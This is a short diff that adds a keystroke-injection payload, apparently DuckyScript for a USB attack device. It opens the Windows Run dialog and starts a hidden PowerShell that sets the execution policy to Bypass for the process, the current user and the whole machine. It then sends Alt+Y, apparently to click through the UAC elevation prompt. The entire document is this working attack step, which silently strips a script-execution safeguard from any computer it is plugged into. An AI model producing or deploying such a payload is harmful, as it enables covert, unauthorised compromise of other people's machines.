@@ -1,0 +1,10 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING powershell -w hidden -nop -ep bypass -c "Set-ExecutionPolicy Bypass -Scope Process
+STRING  -Force;Set-ExecutionPolicy Bypass -Scope CurrentUser -Force;Set-ExecutionPolicy Bypass -Scope
+STRING  LocalMachine -Force"
+ENTER
+DELAY 2500
+ALT y
